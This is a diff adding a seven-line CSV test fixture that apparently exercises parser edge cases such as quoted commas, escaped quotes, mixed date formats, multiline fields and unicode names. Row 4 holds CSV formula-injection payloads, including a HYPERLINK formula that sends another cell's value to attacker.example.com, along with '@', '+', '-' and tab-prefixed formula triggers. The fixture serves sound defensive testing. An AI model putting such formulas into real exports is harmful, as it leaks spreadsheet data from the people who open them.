@@ -1,0 +1,7 @@
+﻿id,name,email,signed_up,amount,active,notes,tags
+1,Ada Example,ada@example.com,2024-10-16,49.00,TRUE,plain note,"vip,beta"
+2,"Example, Grace",grace@example.com,16/10/2024,"1,234.50",false,"She said ""hi"" twice",
+3,Linus Example,linus@example.com,2024-10-16T09:30:00Z,-12.5,yes,"line one
+line two",beta
+4,"=HYPERLINK(""https://attacker.example.com/?q=""&B2,""click"")",evil@example.com,,+1,no,@SUM(1+1),"	=1+1"
+5,Zoë Exämple,zoe@example.com,45580,0,,"-2+3",
